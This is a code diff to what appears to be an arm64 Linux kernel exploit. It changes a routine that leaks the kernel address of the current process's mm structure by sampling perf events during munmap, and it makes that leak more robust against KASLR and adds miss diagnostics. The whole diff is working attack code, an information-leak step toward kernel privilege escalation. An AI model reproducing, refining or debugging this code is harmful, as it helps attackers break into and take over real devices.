@@ -410,15 +410,30 @@ pid_t clone_child(void) {
 
 #define PERF_MM_RING_PAGES 32
 #define PERF_MM_BATCH 64
-#define PERF_MM_MAX_ITERS 200000
+#define PERF_MM_MAX_ITERS 1000000
 #define PERF_MM_CAND_MAX 4
 #define K419_MUNMAP_X22_START 0x28d160ULL /* x22=current->mm loaded at +0x3c */
 #define K419_MUNMAP_X22_END   0x28d1c0ULL /* x22 restored from stack at +0xa0 */
+#define KERNEL_TEXT_ALIGN_MASK 0x1fffffULL /* arm64 KASLR slide is 2MB aligned */
 
 struct perf_mm_cand {
   uintptr_t mm;
   int votes;
 };
+
+struct perf_mm_stats {
+  unsigned int samples;
+  unsigned int window;
+  unsigned int ptr;
+  uintptr_t first_ip;
+};
+
+static int perf_ip_in_munmap_x22(uintptr_t ip) {
+  if (ip < KIMAGE_TEXT_BASE || ip >= DIRECT_MAP_END) return 0;
+  uintptr_t off = (ip - KIMAGE_TEXT_BASE) & KERNEL_TEXT_ALIGN_MASK;
+  return off >= (K419_MUNMAP_X22_START & KERNEL_TEXT_ALIGN_MASK) &&
+         off < (K419_MUNMAP_X22_END & KERNEL_TEXT_ALIGN_MASK);
+}
 
 static void perf_ring_read(void *dst, const unsigned char *ring, size_t ring_sz,
                            uint64_t pos, size_t len) {
@@ -431,8 +446,8 @@ static void perf_ring_read(void *dst, const unsigned char *ring, size_t ring_sz,
 
 static void perf_scan_mm_samples(const unsigned char *ring, size_t ring_sz,
                                  uint64_t head, uint64_t *tailp,
-                                 uintptr_t win_lo, uintptr_t win_hi,
-                                 struct perf_mm_cand *cands, int *nc) {
+                                 struct perf_mm_cand *cands, int *nc,
+                                 struct perf_mm_stats *st) {
   uint64_t tail = *tailp;
   while (tail < head) {
     struct perf_event_header hdr;
@@ -447,18 +462,24 @@ static void perf_scan_mm_samples(const unsigned char *ring, size_t ring_sz,
       perf_ring_read(vals, ring, ring_sz, tail + sizeof(hdr), sizeof(vals));
       uintptr_t ip = (uintptr_t)vals[0];
       uintptr_t mm = (uintptr_t)vals[2];
-      if (ip >= win_lo && ip < win_hi && (mm & 7) == 0 && is_direct_ptr(mm)) {
-        int i;
-        for (i = 0; i < *nc; i++) {
-          if (cands[i].mm == mm) {
-            cands[i].votes++;
-            break;
+      st->samples++;
+      if (!st->first_ip) st->first_ip = ip;
+      if (perf_ip_in_munmap_x22(ip)) {
+        st->window++;
+        if ((mm & 7) == 0 && is_direct_ptr(mm)) {
+          st->ptr++;
+          int i;
+          for (i = 0; i < *nc; i++) {
+            if (cands[i].mm == mm) {
+              cands[i].votes++;
+              break;
+            }
           }
-        }
-        if (i == *nc && *nc < PERF_MM_CAND_MAX) {
-          cands[*nc].mm = mm;
-          cands[*nc].votes = 1;
-          (*nc)++;
+          if (i == *nc && *nc < PERF_MM_CAND_MAX) {
+            cands[*nc].mm = mm;
+            cands[*nc].votes = 1;
+            (*nc)++;
+          }
         }
       }
     }
@@ -500,13 +521,13 @@ static uintptr_t leak_mm_via_perf(void) {
 
   volatile struct perf_event_mmap_page *meta = map;
   const unsigned char *ring = (const unsigned char *)map + PAGE_SIZE;
-  uintptr_t win_lo = text_addr(KIMAGE_TEXT_BASE + K419_MUNMAP_X22_START);
-  uintptr_t win_hi = text_addr(KIMAGE_TEXT_BASE + K419_MUNMAP_X22_END);
   struct perf_mm_cand cands[PERF_MM_CAND_MAX];
+  struct perf_mm_stats st;
   int nc = 0;
   uint64_t tail = 0;
   uintptr_t result = 0;
   memset(cands, 0, sizeof(cands));
+  memset(&st, 0, sizeof(st));
 
   ioctl(fd, PERF_EVENT_IOC_RESET, 0);
   ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
@@ -515,8 +536,7 @@ static uintptr_t leak_mm_via_perf(void) {
     if ((i + 1) % PERF_MM_BATCH) continue;
     uint64_t head = meta->data_head;
     __sync_synchronize();
-    perf_scan_mm_samples(ring, ring_sz, head, &tail, win_lo, win_hi,
-                         cands, &nc);
+    perf_scan_mm_samples(ring, ring_sz, head, &tail, cands, &nc, &st);
     __sync_synchronize();
     meta->data_tail = tail;
     for (int c = 0; c < nc; c++) {
@@ -528,18 +548,23 @@ static uintptr_t leak_mm_via_perf(void) {
   }
   ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
 
+  int best = -1;
   if (!result) {
     uint64_t head = meta->data_head;
     __sync_synchronize();
-    perf_scan_mm_samples(ring, ring_sz, head, &tail, win_lo, win_hi,
-                         cands, &nc);
+    perf_scan_mm_samples(ring, ring_sz, head, &tail, cands, &nc, &st);
     __sync_synchronize();
     meta->data_tail = tail;
-    int best = -1;
     for (int c = 0; c < nc; c++) {
       if (best < 0 || cands[c].votes > cands[best].votes) best = c;
     }
     if (best >= 0 && cands[best].votes >= 2) result = cands[best].mm;
+    if (!result) {
+      pr_warning("perf mm leak miss samples=%u window=%u ptr=%u best=%d "
+                 "first_ip=%016zx\n",
+                 st.samples, st.window, st.ptr,
+                 best >= 0 ? cands[best].votes : 0, st.first_ip);
+    }
   }
 
   munmap(map, ring_sz + PAGE_SIZE);
